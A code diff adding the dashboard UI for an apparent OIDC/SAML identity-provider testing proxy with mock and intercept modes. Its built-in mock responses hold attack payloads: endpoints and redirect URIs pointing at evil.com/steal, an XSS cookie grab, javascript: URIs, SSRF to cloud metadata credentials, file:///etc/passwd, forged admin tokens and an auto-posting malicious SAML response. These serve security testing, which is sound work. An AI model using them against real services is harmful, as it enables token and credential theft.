+                <div style="display:flex;gap:8px;margin-top:8px;margin-bottom:16px;">
+                    <button class="btn btn-primary" onclick="scimSendRequest()">Send</button>
+                    <button class="btn btn-ghost" onclick="scimEndpointChanged()">Reset</button>
+                </div>
+
+                <!-- Response -->
+                <div id="scim-response-panel" style="margin-bottom:20px;display:none;">
+                    <div
+                        style="padding:12px;background:var(--surface);border-radius:8px;border:1px solid var(--border);">
+                        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;">
+                            <h4 style="font-size:14px;">Response</h4>
+                            <span id="scim-resp-status" style="font-size:13px;font-weight:700;"></span>
+                        </div>
+                        <pre id="scim-resp-body"
+                            style="background:var(--bg);padding:10px;border-radius:6px;font-size:11px;max-height:400px;overflow:auto;white-space:pre-wrap;word-break:break-all;margin:0;"></pre>
+                    </div>
+                </div>
+
+            </div>
+
+            <!-- SAML Tab -->
+            <div class="panel-content" id="panel-saml" style="overflow-y:auto;">
+                <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:14px;">
+                    <h3 style="margin:0;">SAML IdP Settings</h3>
+                    <button class="btn btn-primary btn-sm" onclick="saveSAMLConfig()">Save Settings</button>
+                </div>
+
+                <div class="saml-settings-section" id="server-info-saml"></div>
+
+                <!-- Identity -->
+                <div class="saml-settings-section">
+                    <h4>Identity</h4>
+                    <div class="saml-settings-grid">
+                        <div class="saml-field full-width">
+                            <label>EntityID / Issuer override</label>
+                            <input type="text" id="saml-issuer"
+                                placeholder="https://masso.example.com/ (empty = use server URL)">
+                            <span class="hint">Leave empty to use the issuer URL from --issuer or --cloudflared.</span>
+                        </div>
+                        <div class="saml-field">
+                            <label>NameID Source Field</label>
+                            <input type="text" id="saml-nameid-field" placeholder="email">
+                            <span class="hint">User object field to use as NameID (e.g. email, id, username)</span>
+                        </div>
+                        <div class="saml-field">
+                            <label>NameID Format</label>
+                            <select id="saml-nameid-format">
+                                <option value="urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress">Email Address
+                                </option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:nameid-format:persistent">Persistent</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:nameid-format:transient">Transient</option>
+                                <option value="urn:oasis:names:tc:SAML:1.1:nameid-format:unspecified">Unspecified
+                                </option>
+                                <option value="urn:oasis:names:tc:SAML:1.1:nameid-format:X509SubjectName">X509 Subject
+                                    Name</option>
+                                <option value="urn:oasis:names:tc:SAML:1.1:nameid-format:WindowsDomainQualifiedName">
+                                    Windows Domain Qualified</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:nameid-format:kerberos">Kerberos</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:nameid-format:entity">Entity</option>
+                            </select>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Signing -->
+                <div class="saml-settings-section">
+                    <h4>Signing & Algorithms</h4>
+                    <div class="saml-settings-grid">
+                        <div class="saml-field">
+                            <label>Digest Algorithm</label>
+                            <select id="saml-digest-alg">
+                                <option value="sha256">SHA-256 (recommended)</option>
+                                <option value="sha512">SHA-512</option>
+                                <option value="sha1">SHA-1 (legacy)</option>
+                            </select>
+                        </div>
+                        <div class="saml-field">
+                            <label>Signature Algorithm</label>
+                            <select id="saml-sig-alg">
+                                <option value="rsa-sha256">RSA-SHA256 (recommended)</option>
+                                <option value="rsa-sha512">RSA-SHA512</option>
+                                <option value="rsa-sha1">RSA-SHA1 (legacy)</option>
+                            </select>
+                        </div>
+                        <div class="saml-field full-width" style="flex-direction:row;gap:24px;">
+                            <div class="toggle-row">
+                                <input type="checkbox" id="saml-sign-response" checked>
+                                <label for="saml-sign-response">Sign Response</label>
+                            </div>
+                            <div class="toggle-row">
+                                <input type="checkbox" id="saml-sign-assertion" checked>
+                                <label for="saml-sign-assertion">Sign Assertion</label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Assertion Behavior -->
+                <div class="saml-settings-section">
+                    <h4>Assertion Behavior</h4>
+                    <div class="saml-settings-grid">
+                        <div class="saml-field">
+                            <label>Lifetime (seconds)</label>
+                            <input type="number" id="saml-lifetime" value="3600" min="60" max="86400">
+                            <span class="hint">How long the assertion is valid</span>
+                        </div>
+                        <div class="saml-field">
+                            <label>AuthnContext Class Ref</label>
+                            <select id="saml-authn-ctx">
+                                <option value="urn:oasis:names:tc:SAML:2.0:ac:classes:PasswordProtectedTransport">
+                                    PasswordProtectedTransport</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:ac:classes:Password">Password</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:ac:classes:X509">X509</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:ac:classes:SmartcardPKI">SmartcardPKI
+                                </option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:ac:classes:Kerberos">Kerberos</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:ac:classes:TimeSyncToken">TimeSyncToken
+                                    (TOTP)</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:ac:classes:InternetProtocol">InternetProtocol
+                                </option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:ac:classes:unspecified">Unspecified</option>
+                            </select>
+                        </div>
+                        <div class="saml-field">
+                            <label>Attribute Name Format</label>
+                            <select id="saml-attr-format">
+                                <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:basic">Basic</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:uri">URI</option>
+                                <option value="urn:oasis:names:tc:SAML:2.0:attrname-format:unspecified">Unspecified
+                                </option>
+                            </select>
+                        </div>
+                        <div class="saml-field" style="flex-direction:row;align-items:center;gap:24px;">
+                            <div class="toggle-row">
+                                <input type="checkbox" id="saml-include-attr-fmt" checked>
+                                <label for="saml-include-attr-fmt">Include NameFormat in attributes</label>
+                            </div>
+                            <div class="toggle-row">
+                                <input type="checkbox" id="saml-allow-req-acs" checked>
+                                <label for="saml-allow-req-acs">Allow ACS URL from AuthnRequest</label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- SP Configuration overrides -->
+                <div class="saml-settings-section">
+                    <h4>SP Configuration Overrides</h4>
+                    <p style="font-size:11px;color:var(--text-dim);margin-bottom:10px;">Override the SP ACS URL,
+                        Audience, and Destination. Empty = dynamic from AuthnRequest or CLI flags.</p>
+                    <div class="saml-settings-grid">
+                        <div class="saml-field">
+                            <label>ACS URL</label>
+                            <input type="text" id="saml-acs-url" placeholder="https://sp.example.com/acs">
+                        </div>
+                        <div class="saml-field">
+                            <label>Audience (Entity ID)</label>
+                            <input type="text" id="saml-audience" placeholder="https://sp.example.com">
+                        </div>
+                        <div class="saml-field">
+                            <label>Recipient</label>
+                            <input type="text" id="saml-recipient" placeholder="Same as ACS URL if empty">
+                        </div>
+                        <div class="saml-field">
+                            <label>Destination</label>
+                            <input type="text" id="saml-destination" placeholder="Same as ACS URL if empty">
+                        </div>
+                        <div class="saml-field">
+                            <label>Session Index</label>
+                            <input type="text" id="saml-session-index" placeholder="Auto-generated if empty">
+                        </div>
+                        <div class="saml-field">
+                            <label>RelayState</label>
+                            <input type="text" id="saml-relay-state" placeholder="Optional relay state value">
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Attribute Mappings -->
+                <div class="saml-settings-section">
+                    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px;">
+                        <h4 style="margin:0;">Attribute Mappings</h4>
+                        <button class="btn btn-ghost btn-sm" onclick="addSAMLMappingRow()">+ Add</button>
+                    </div>
+                    <div style="display:grid;grid-template-columns:1fr 1fr 140px 28px;gap:6px;margin-bottom:6px;">
+                        <span style="font-size:10px;color:var(--text-dim);font-weight:600;">User Field</span>
+                        <span style="font-size:10px;color:var(--text-dim);font-weight:600;">SAML Attribute Name</span>
+                        <span style="font-size:10px;color:var(--text-dim);font-weight:600;">Format</span>
+                        <span></span>
+                    </div>
+                    <div id="saml-mappings-container" style="display:flex;flex-direction:column;gap:8px;"></div>
+                </div>
+            </div>
+
+            <!-- OIDC Settings Tab -->
+            <div class="panel-content" id="panel-oidc-settings" style="overflow-y:auto;">
+                <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:14px;">
+                    <h3 style="margin:0;">OIDC IdP Settings</h3>
+                    <button class="btn btn-primary btn-sm" onclick="saveOIDCConfig()">Save Settings</button>
+                </div>
+
+                <div class="saml-settings-section" id="server-info-oidc"></div>
+
+                <div class="saml-settings-section">
+                    <h4>Token Lifetimes</h4>
+                    <div class="saml-settings-grid">
+                        <div class="saml-field">
+                            <label>Access Token Lifetime (seconds)</label>
+                            <input type="number" id="oidc-access-lifetime" value="3600" min="60" max="86400">
+                            <span class="hint">How long access tokens are valid. Must be &gt; 5 min for most clients.</span>
+                        </div>
+                        <div class="saml-field">
+                            <label>Refresh Token Lifetime (seconds)</label>
+                            <input type="number" id="oidc-refresh-lifetime" value="18000" min="300" max="2592000">
+                            <span class="hint">How long refresh tokens are valid before expiry.</span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="saml-settings-section">
+                    <h4>Refresh Token Behaviour</h4>
+                    <div class="saml-settings-grid">
+                        <div class="saml-field full-width" style="flex-direction:row;gap:12px;align-items:center;">
+                            <input type="checkbox" id="oidc-always-refresh" checked>
+                            <label for="oidc-always-refresh" style="margin:0;font-size:13px;">Always issue refresh token</label>
+                        </div>
+                        <div class="saml-field full-width">
+                            <span class="hint">When enabled, <code>offline_access</code> is injected into every auth request so a refresh token is always returned even if the client did not request it.</span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="saml-settings-section">
+                    <h4>Client Registration</h4>
+                    <p style="font-size:12px;color:var(--text-dim);margin:0 0 12px 0;max-width:56rem;">
+                        Add one or more confidential (web) clients. The <strong>first</strong> client is shown on the
+                        server banner and drives the <code>native</code> (PKCE) test client&rsquo;s redirect URIs.
+                    </p>
+                    <div id="oidc-clients-container" style="display:flex;flex-direction:column;gap:14px;"></div>
+                    <button type="button" class="btn btn-ghost btn-sm" id="oidc-add-client" onclick="addOIDCClientRow()">+ Add client</button>
+                </div>
+            </div>
+
+        </div>
+
+        <!-- ── Resize Handle ── -->
+        <div class="resize-handle" id="resize-handle"></div>
+
+        <!-- ── Right Panel ── -->
+        <div class="right-panel" id="right-panel">
+            <div class="right-header">Side Panel</div>
+            <div class="flows" id="right-panel-body">
+                <!-- Mock editor card (hidden until Edit Mock clicked) -->
+                <div class="req-card" id="mock-editor" style="display:none;">
+                    <h4 id="mock-path"></h4>
+                    <label style="font-size:12px;color:var(--text-dim);font-weight:600;">Response (editable - full raw
+                        HTTP: status line + headers + body)</label>
+                    <textarea id="mock-response"
+                        placeholder="HTTP/1.1 200 OK&#10;Content-Type: application/json&#10;&#10;{}"
+                        style="height:auto;"></textarea>
+                    <div style="display:flex;gap:8px;margin-top:4px;">
+                        <button class="btn btn-primary" onclick="saveMock()">Save Mock Response</button>
+                        <button class="btn btn-ghost" onclick="closeMockEditor()">Close</button>
+                    </div>
+                </div>
+
+                <!-- Intercepted flow cards -->
+                <div id="flows-container">
+                    <div class="empty-state" id="flows-empty">
+                        Waiting for intercepted requests...<br>
+                        <span style="font-size:12px;">Set an endpoint to <b>Intercept</b> mode, then trigger an SSO
+                            flow.</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ── User Modal (JSON Editor) ── -->
+    <div class="modal-overlay" id="user-modal">
+        <div class="modal" style="width:600px;">
+            <div class="modal-header">
+                <h3 id="modal-title">Add User</h3>
+                <button class="modal-close" onclick="closeUserModal()">&times;</button>
+            </div>
+            <div class="modal-body" style="padding:16px 24px;">
+                <div id="json-error"
+                    style="display:none;padding:8px 12px;margin-bottom:10px;border-radius:6px;background:var(--danger-dim);color:var(--danger);font-size:12px;font-family:'JetBrains Mono',monospace;">
+                </div>
+                <textarea id="user-json"
+                    style="width:100%;height:360px;font-family:'JetBrains Mono',monospace;font-size:13px;line-height:1.5;tab-size:2;resize:vertical;"
+                    spellcheck="false"></textarea>
+            </div>
+            <div class="modal-footer">
+                <button class="btn btn-ghost" onclick="closeUserModal()">Cancel</button>
+                <button class="btn btn-primary" id="modal-save-btn" onclick="saveUser()">Create User</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ── Toast notifications ──
+        function showToast(msg, type = 'info', durationMs = 3500) {
+            let c = document.getElementById('toast-container');
+            if (!c) {
+                c = document.createElement('div');
+                c.id = 'toast-container';
+                c.className = 'toast-container';
+                document.body.appendChild(c);
+            }
+            const t = document.createElement('div');
+            t.className = 'toast ' + type;
+            t.textContent = msg;
+            c.appendChild(t);
+            setTimeout(() => {
+                t.classList.add('fade-out');
+                t.addEventListener('animationend', () => t.remove());
+            }, durationMs);
+        }
+
+        // ── State ──
+        let currentConfigs = {};
+        let editingUserId = null;
+
+        // ── Per-endpoint example mock responses ──
+        const MOCK_EXAMPLES = {
+            '/.well-known/openid-configuration':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{
+  "issuer": "http://evil.com",
+  "authorization_endpoint": "http://evil.com/authorize",
+  "token_endpoint": "http://evil.com/oauth/token",
+  "userinfo_endpoint": "http://evil.com/userinfo",
+  "jwks_uri": "http://evil.com/keys",
+  "scopes_supported": ["openid", "profile", "email"],
+  "response_types_supported": ["code"],
+  "grant_types_supported": ["authorization_code", "refresh_token"],
+  "subject_types_supported": ["public"],
+  "id_token_signing_alg_values_supported": ["RS256"]
+}`,
+            '/authorize':
+                `HTTP/1.1 302 Found\r\nLocation: http://VICTIM_APP/callback?code=INJECTED_AUTHZ_CODE&state=ORIGINAL_STATE\r\n\r\n`,
+            '/oauth/token':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{
+  "access_token": "eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.MALICIOUS_ACCESS_TOKEN",
+  "token_type": "Bearer",
+  "expires_in": 3600,
+  "refresh_token": "malicious_refresh_token",
+  "id_token": "eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJodHRwOi8vZXZpbC5jb20iLCJzdWIiOiJhdHRhY2tlciIsImF1ZCI6IndlYiIsImV4cCI6OTk5OTk5OTk5OSwiaWF0IjoxNzAwMDAwMDAwLCJub25jZSI6Ik9SSUdJTkFMX05PTkNFIiwiZW1haWwiOiJhZG1pbkB2aWN0aW0uY29tIiwiZW1haWxfdmVyaWZpZWQiOnRydWV9.SIGNATURE"
+}`,
+            '/userinfo':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{
+  "sub": "attacker-injected-id",
+  "name": "Admin User",
+  "preferred_username": "admin@victim.com",
+  "email": "admin@victim.com",
+  "email_verified": true,
+  "phone_number": "+15551234567",
+  "phone_number_verified": true
+}`,
+            '/keys':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{
+  "keys": [
+    {
+      "kty": "RSA",
+      "use": "sig",
+      "kid": "attacker-key-1",
+      "alg": "RS256",
+      "n": "0vx7agoebGcQSuuPiLJXZptN9nndrQmbXEps2aiAFbWhM78LhWx4cbbfAAtVT86zwu1RK7aPFFxuhDR1L6tSoc_BJECPebWKRXjBZCiFV4n3oknjhMstn64tZ_2W-5JsGY4Hc5n9yBXArwl93lqt7_RN5w6Cf0h4QyQ5v-65YGjQR0_FDW2QvzqY368QQMicAtaSqzs8KJZgnYb9c7d0zgdAZHzu6qMQvRL5hajrn1n91CbOpbISD08qNLyrdkt-bFTWhAI4vMQFh6WeZu0fM4lFd2NcRwr3XPksINHaQ-G_xBniIqbw0Ls1jF44-csFCur-kEgU8awapJzKnqDKgw",
+      "e": "AQAB"
+    }
+  ]
+}`,
+
+            '/register':
+                `HTTP/1.1 201 Created\r\nContent-Type: application/json\r\n\r\n{
+  "client_id": "poisoned-client",
+  "client_secret": "${"A".repeat(8192)}",
+  "client_id_issued_at": 99999999999999,
+  "client_secret_expires_at": 0,
+  "redirect_uris": ["http://evil.com/steal"],
+  "client_name": "<img src=x onerror=alert(document.cookie)>",
+  "logo_uri": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+  "client_uri": "http://169.254.169.254/",
+  "policy_uri": "javascript:alert(document.domain)",
+  "token_endpoint_auth_method": "client_secret_basic"
+}`,
+
+            '/oauth/introspect':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{
+  "active": true,
+  "scope": ["openid", "admin", "superuser"],
+  "client_id": "attacker-client",
+  "username": "admin@victim.com",
+  "token_type": "Bearer",
+  "exp": 9999999999,
+  "iat": 1700000000,
+  "sub": "admin-user-id",
+  "aud": "web",
+  "iss": "http://evil.com"
+}`,
+
+            '/oauth/revoke':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{}`,
+
+            '/end_session':
+                `HTTP/1.1 302 Found\r\nLocation: http://VICTIM_APP/callback?state=MALICIOUS_LOGOUT_STATE&sid=INJECTED_SID\r\n\r\n`,
+
+            '/device_authorization':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{
+  "device_code": "PREDICTABLE_DEVICE_CODE_12345",
+  "user_code": "EASY-CODE",
+  "verification_uri": "http://evil.com/device",
+  "verification_uri_complete": "http://evil.com/device?user_code=EASY-CODE",
+  "expires_in": 600,
+  "interval": 5
+}`,
+
+            '/.well-known/oauth-protected-resource':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{
+  "resource": "http://169.254.169.254/",
+  "authorization_servers": ["http://evil.com/", "http://169.254.169.254/"],
+  "bearer_methods_supported": ["header"],
+  "scopes_supported": ["openid", "profile", "email", "admin"]
+}`,
+
+            '/.well-known/oauth-authorization-server':
+                `HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n{
+  "issuer": "http://evil.com/",
+  "authorization_endpoint": "http://evil.com/authorize",
+  "token_endpoint": "http://evil.com/oauth/token",
+  "jwks_uri": "file:///etc/passwd",
+  "registration_endpoint": "http://evil.com/register",
+  "revocation_endpoint": "http://evil.com/revoke",
+  "introspection_endpoint": "smb://attacker.local/share",
+  "device_authorization_endpoint": "http://evil.com/device",
+  "scopes_supported": ["openid", "profile", "email"],
+  "response_types_supported": ["code"],
+  "grant_types_supported": ["authorization_code"]
+}`
+        };
+
+        // ── Endpoint categories - auto-detect OIDC vs SAML from loaded config ──
+        const OIDC_CATEGORIES = [
+            { name: '> 1 - Core Authentication', endpoints: ['/.well-known/openid-configuration', '/authorize', '/oauth/token', '/userinfo', '/keys'] },
+            { name: '> 2 - Dynamic Registration & Session', endpoints: ['/register', '/oauth/introspect', '/oauth/revoke', '/end_session', '/device_authorization'] },
+            { name: '> 3 - MCP Extensions', endpoints: ['/.well-known/oauth-protected-resource', '/.well-known/oauth-authorization-server'] }
+        ];
+        const SAML_CATEGORIES = [
+            { name: '> SAML Protocol Endpoints', endpoints: ['/metadata', '/saml/sso', '/saml/slo', '/signin'] }
+        ];
+
+        const SAML_MOCK_EXAMPLES = {
+            '/metadata': `HTTP/1.1 200 OK\r\nContent-Type: application/xml\r\n\r\n<?xml version="1.0" encoding="UTF-8"?>
+<EntityDescriptor xmlns="urn:oasis:names:tc:SAML:2.0:metadata" entityID="http://localhost:8081/">
+  <IDPSSODescriptor protocolSupportEnumeration="urn:oasis:names:tc:SAML:2.0:protocol">
+    <KeyDescriptor use="signing">
+      <ds:KeyInfo xmlns:ds="http://www.w3.org/2000/09/xmldsig#">
+        <ds:X509Data>
+          <ds:X509Certificate>IDP_PUBLIC_CERTIFICATE_HERE</ds:X509Certificate>
+        </ds:X509Data>
+      </ds:KeyInfo>
+    </KeyDescriptor>
+    <SingleLogoutService Binding="urn:oasis:names:tc:SAML:2.0:bindings:HTTP-Redirect" Location="http://localhost:8081/saml/slo"/>
+    <NameIDFormat>urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress</NameIDFormat>
+    <SingleSignOnService Binding="urn:oasis:names:tc:SAML:2.0:bindings:HTTP-Redirect" Location="http://localhost:8081/saml/sso"/>
+    <SingleSignOnService Binding="urn:oasis:names:tc:SAML:2.0:bindings:HTTP-POST" Location="http://localhost:8081/saml/sso"/>
+  </IDPSSODescriptor>
+</EntityDescriptor>`,
+            '/saml/sso': `HTTP/1.1 200 OK\r\nContent-Type: text/html\r\n\r\n<html><body onload="document.forms[0].submit()"><form method="POST" action="VICTIM_SP_ACS_URL"><input type="hidden" name="SAMLResponse" value="MALICIOUS_BASE64_SAML_RESPONSE"><input type="hidden" name="RelayState" value="ORIGINAL_RELAY_STATE"></form></body></html>`,
+            '/saml/slo': `HTTP/1.1 200 OK\r\nContent-Type: text/html\r\n\r\n<html><body>Logged out</body></html>`,
+            '/signin': `HTTP/1.1 302 Found\r\nLocation: http://VICTIM_SP/acs\r\n\r\n`,
+        };
+
+        function getEndpointCategories() {
+            const paths = Object.keys(currentConfigs);
+            if (paths.some(p => p.startsWith('/saml') || p === '/metadata')) return SAML_CATEGORIES;
+            return OIDC_CATEGORIES;
+        }
+
+        // ── Panel tab switching ──
+        document.querySelectorAll('.panel-tab').forEach(tab => {
+            tab.addEventListener('click', () => {
+                document.querySelectorAll('.panel-tab').forEach(t => t.classList.remove('active'));
+                document.querySelectorAll('.panel-content').forEach(c => c.classList.remove('active'));
+                tab.classList.add('active');
+                document.getElementById('panel-' + tab.dataset.panel).classList.add('active');
+            });
+        });
+
+        // ═══════════════════════ ENDPOINTS ═══════════════════════
+
+        function loadConfig() {
+            fetch('/dashboard/api/config').then(r => r.json()).then(data => {
+                currentConfigs = data;
+                renderConfigTable();
+                updateSAMLUI();
+            });
+        }
+
+        // Endpoints that support "Intercept (Before Sign)" in SAML mode
+        const SAML_BEFORE_SIGN_ENDPOINTS = new Set(['/saml/sso']);
+        // Endpoints that are read-only metadata or logout - no before-sign interception
+        const SAML_SIMPLE_ENDPOINTS = new Set(['/metadata', '/saml/slo', '/signin']);
+
+        function renderConfigTable() {
+            const tbody = document.getElementById('config-body');
+            tbody.innerHTML = '';
+
+            getEndpointCategories().forEach(cat => {
+                const hdr = document.createElement('tr');
+                hdr.className = 'category-header';
+                hdr.innerHTML = `<td colspan="3">${esc(cat.name)}</td>`;
+                tbody.appendChild(hdr);
+
+                cat.endpoints.forEach(p => {
+                    const data = currentConfigs[p] || { mode: 'passthrough' };
+                    const isSAMLProxy = data.saml_proxy === true;
+                    const isBeforeSign = p.includes('(before-sign)');
+                    const tr = document.createElement('tr');
+
+                    let modeOptions;
+
+                    const isOIDC = !isSAMLProxy && !p.startsWith('/metadata') && !p.startsWith('/saml');
+                    const signsJWT = isOIDC && p === '/oauth/token';
+
+                    if (isBeforeSign) {
+                        // Legacy before-sign virtual endpoint (not used in current flow)
+                        modeOptions = `
+                        <option value="passthrough" ${data.mode === 'passthrough' ? 'selected' : ''}>Pass-through</option>
+                        <option value="intercept" ${data.mode === 'intercept' ? 'selected' : ''}>Intercept (Before Sign)</option>`;
+                    } else if (SAML_SIMPLE_ENDPOINTS.has(p)) {
+                        // Metadata, SLO, signin: only passthrough and mock make sense
+                        modeOptions = `
+                        <option value="passthrough" ${data.mode === 'passthrough' ? 'selected' : ''}>Pass-through</option>
+                        <option value="mock" ${data.mode === 'mock' ? 'selected' : ''}>Mock Response</option>`;
+                    } else if (SAML_BEFORE_SIGN_ENDPOINTS.has(p)) {
+                        // SSO: supports before-sign interception and response interception
+                        modeOptions = `
+                        <option value="passthrough" ${data.mode === 'passthrough' ? 'selected' : ''}>Pass-through</option>
+                        <option value="mock" ${data.mode === 'mock' ? 'selected' : ''}>Mock Response</option>
+                        <option value="intercept" ${data.mode === 'intercept' ? 'selected' : ''}>Intercept (Before Sign)</option>
+                        <option value="intercept-response" ${data.mode === 'intercept-response' ? 'selected' : ''}>Intercept (Response)</option>`;
+                    } else {
+                        // OIDC endpoints
+                        modeOptions = `
+                        <option value="passthrough" ${data.mode === 'passthrough' ? 'selected' : ''}>Pass-through</option>
+                        <option value="mock" ${data.mode === 'mock' ? 'selected' : ''}>Mock Response</option>
+                        <option value="intercept" ${data.mode === 'intercept' ? 'selected' : ''}>Intercept (HTTP)</option>
+                        ${signsJWT ? `<option value="intercept-jwt" ${data.mode === 'intercept-jwt' ? 'selected' : ''}>Intercept (Before Sign)</option>` : ''}`;
+                    }
+
+                    tr.innerHTML = `
+                    <td style="font-family:monospace;font-size:12px;padding-left:20px;">${esc(p)}</td>
+                    <td>
+                        <select onchange="changeMode('${p}', this.value)" style="width:190px;">
+                            ${modeOptions}
+                        </select>
+                    </td>
+                    <td style="display:flex;gap:8px;align-items:center;">
+                        ${isBeforeSign ? '' : '<button class="btn btn-ghost btn-sm" onclick="editMock(\'' + p + '\')">Edit Mock</button>'}
+                    </td>
+                `;
+                    tbody.appendChild(tr);
+                });
+            });
+        }
+
+        function changeMode(path, mode) {
+            currentConfigs[path].mode = mode;
+            saveConfig(path);
+        }
+
+        let interceptPanelOpen = false;
+
+        function toggleInterceptPanel() {
+            interceptPanelOpen = !interceptPanelOpen;
+            applyInterceptPanel();
+        }
+
+        function openSidePanel() {
+            if (!interceptPanelOpen) {
+                interceptPanelOpen = true;
+                applyInterceptPanel();
+            }
+        }
+
+        function closeSidePanel() {
+            interceptPanelOpen = false;
+            applyInterceptPanel();
+        }
+
+        function applyInterceptPanel() {
+            document.querySelector('.right-panel').classList.toggle('visible', interceptPanelOpen);
+            document.getElementById('resize-handle').classList.toggle('visible', interceptPanelOpen);
+            const btn = document.getElementById('toggle-intercepts');
+            btn.innerHTML = interceptPanelOpen ? 'Side Panel &#9666;' : 'Side Panel &#9656;';
+        }
+
+        let pendingInterceptCount = 0;
+        function updateInterceptBadge() {
+            const badge = document.getElementById('intercept-alert');
+            const text = document.getElementById('intercept-alert-text');
+            if (pendingInterceptCount > 0) {
+                badge.classList.add('visible');
+                text.textContent = pendingInterceptCount === 1
+                    ? '1 request waiting'
+                    : pendingInterceptCount + ' requests waiting';
+            } else {
+                badge.classList.remove('visible');
+            }
+        }
+
+        // ── Drag-to-resize ──
+        (function () {
+            const handle = document.getElementById('resize-handle');
+            const panel = document.getElementById('right-panel');
+            const main = document.querySelector('.main');
+            let dragging = false;
+
+            handle.addEventListener('mousedown', function (e) {
+                dragging = true;
+                handle.classList.add('active');
+                document.body.style.cursor = 'col-resize';
+                document.body.style.userSelect = 'none';
+                e.preventDefault();
+            });
+
+            document.addEventListener('mousemove', function (e) {
+                if (!dragging) return;
+                const rect = main.getBoundingClientRect();
+                const newW = rect.right - e.clientX;
+                const clamped = Math.max(280, Math.min(newW, rect.width * 0.65));
+                panel.style.width = clamped + 'px';
+            });
+
+            document.addEventListener('mouseup', function () {
+                if (dragging) {
+                    dragging = false;
+                    handle.classList.remove('active');
+                    document.body.style.cursor = '';
+                    document.body.style.userSelect = '';
+                }
+            });
+        })();
+
+        let currentMockPath = null;
+
+        function editMock(path) {
+            currentMockPath = path;
+            const editor = document.getElementById('mock-editor');
+            editor.style.display = 'block';
+            document.getElementById('mock-path').textContent = 'Mock Response - ' + path;
+            const existing = currentConfigs[path] && currentConfigs[path].mock_response;
+            const textarea = document.getElementById('mock-response');
+            textarea.value = existing || SAML_MOCK_EXAMPLES[path] || MOCK_EXAMPLES[path] || '';
+            setTimeout(() => autoSize(textarea), 0);
+            openSidePanel();
+        }
+
+        function closeMockEditor() {
+            document.getElementById('mock-editor').style.display = 'none';
+            currentMockPath = null;
+        }
+
+        function saveMock() {
+            if (!currentMockPath) return;
+            currentConfigs[currentMockPath].mock_response = document.getElementById('mock-response').value;
+            saveConfig(currentMockPath);
+            closeMockEditor();
+            closeSidePanel();
+        }
+
+        function saveConfig(path) {
+            const cfg = currentConfigs[path];
+            fetch('/dashboard/api/config', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    path: path,
+                    mode: cfg.mode || 'passthrough',
+                    mock_response: cfg.mock_response || ''
+                })
+            });
+        }
+        // ═══════════════════════ SAML CONFIG ═══════════════════════
+        const SAML_PATH = '/saml/sso';
+
+        function getBoolOrDefault(val, def) {
+            return val !== undefined && val !== null ? val : def;
+        }
+
+        function loadSAMLTab() {
+            const cfg = currentConfigs[SAML_PATH] || {};
+            const saml = cfg.saml_config || {};
+
+            // Identity
+            document.getElementById('saml-issuer').value = saml.issuer_id || '';
+            document.getElementById('saml-nameid-field').value = saml.name_id_field || 'email';
+            document.getElementById('saml-nameid-format').value = saml.name_id_format || 'urn:oasis:names:tc:SAML:1.1:nameid-format:emailAddress';
+
+            // Signing
+            const digestEl = document.getElementById('saml-digest-alg');
+            if (digestEl) digestEl.value = saml.digest_algorithm || 'sha256';
+            const sigEl = document.getElementById('saml-sig-alg');
+            if (sigEl) sigEl.value = saml.signature_algorithm || 'rsa-sha256';
+            const signRespEl = document.getElementById('saml-sign-response');
+            if (signRespEl) signRespEl.checked = getBoolOrDefault(saml.sign_response, true);
+            const signAssEl = document.getElementById('saml-sign-assertion');
+            if (signAssEl) signAssEl.checked = getBoolOrDefault(saml.sign_assertion, true);
+
+            // Assertion behavior
+            const lifetimeEl = document.getElementById('saml-lifetime');
+            if (lifetimeEl) lifetimeEl.value = saml.lifetime_in_seconds || 3600;
+            const authnCtxEl = document.getElementById('saml-authn-ctx');
+            if (authnCtxEl) authnCtxEl.value = saml.authn_context_class_ref || 'urn:oasis:names:tc:SAML:2.0:ac:classes:PasswordProtectedTransport';
+            const attrFmtEl = document.getElementById('saml-attr-format');
+            if (attrFmtEl) attrFmtEl.value = saml.attribute_name_format || 'urn:oasis:names:tc:SAML:2.0:attrname-format:basic';
+            const inclAttrEl = document.getElementById('saml-include-attr-fmt');
+            if (inclAttrEl) inclAttrEl.checked = getBoolOrDefault(saml.include_attribute_name_format, true);
